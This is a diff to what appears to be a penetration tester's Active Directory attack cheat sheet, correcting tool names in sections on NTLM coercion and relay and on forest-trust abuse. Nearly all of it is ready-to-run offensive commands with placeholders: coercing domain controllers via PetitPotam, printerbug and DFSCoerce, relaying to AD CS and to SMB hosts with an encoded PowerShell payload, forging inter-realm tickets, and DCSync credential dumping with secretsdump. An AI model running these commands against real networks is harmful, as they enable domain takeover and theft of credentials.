@@ -170,9 +170,12 @@ impacket-ntlmrelayx -t http://<ca-host>/certsrv/ -template DomainController   # 
 impacket-ntlmrelayx -tf targets.txt -smb2support -c 'powershell -enc ...'      # SMB, no signing
 # 2) Then coerce a victim (ideally a DC machine account) to authenticate to the relay:
 coercer coerce -u <user> -p <pass> -t <victim> -l <your-ip> -d <domain>        # all methods
-impacket-petitpotam <your-ip> <victim>          # MS-EFSRPC (PetitPotam)
-printerbug.py '<domain>/<user>:<pass>'@<victim> <your-ip>   # MS-RPRN (spooler)
-dfscoerce.py -u <user> -p <pass> <your-ip> <victim>         # MS-DFSNM
+# Per-vector, apt-native names (there is NO impacket-petitpotam / dfscoerce binary — both
+# are git-clone upstreams; coercer implements the same vectors, printerbug ships via apt
+# `krbrelayx` as `printerbug`, no .py). Full notes in ~/hacktheplanet "Coercion -> relay".
+coercer coerce -t <victim> -l <your-ip> -u <user> -p <pass> -d <domain> --filter-method-name Efs      # MS-EFSRPC (PetitPotam)
+printerbug <domain>/<user>:<pass>@<victim> <your-ip>                                                   # MS-RPRN (spooler)
+coercer coerce -t <victim> -l <your-ip> -u <user> -p <pass> -d <domain> --filter-protocol-name MS-DFSNM  # MS-DFSNM (DFSCoerce) — DCs only
 # 3) Find where signing is off first (relay only lands there):
 nxc smb <cidr> -u <user> -p <pass> --gen-relay-list targets.txt   # SMB-signing:False hosts
 ////////////////////////////////////////
@@ -224,7 +227,8 @@ impacket-ticketer -nthash <child-krbtgt> -domain-sid <child-sid> -domain child.<
 # Trust key abuse → forge an inter-realm TGT across a trust (-spn krbtgt/<trusted-domain>).
 # Map trusts and their direction/transitivity BEFORE you assume a path:
 nxc ldap <dc-ip> -u <user> -p <pass> -M enum_trusts
-impacket-dsdump / bloodhound "Cross-domain" edges       # BloodHound shows the forest graph
+impacket-secretsdump -just-dc <root-dom>/<user>@<root-dc-ip>   # DCSync the forest root once trusted
+# bloodhound "Cross-domain" edges show the forest graph (there is no impacket-dsdump binary)
 # PKINIT across trusts, foreign-group membership, and unconstrained-delegation on a
 # trusting forest's DC are the quiet routes — read ~/evasion §"advanced AD" for the
 # hardened-environment versions (PAC, FAST/Kerberos armoring, selective auth).
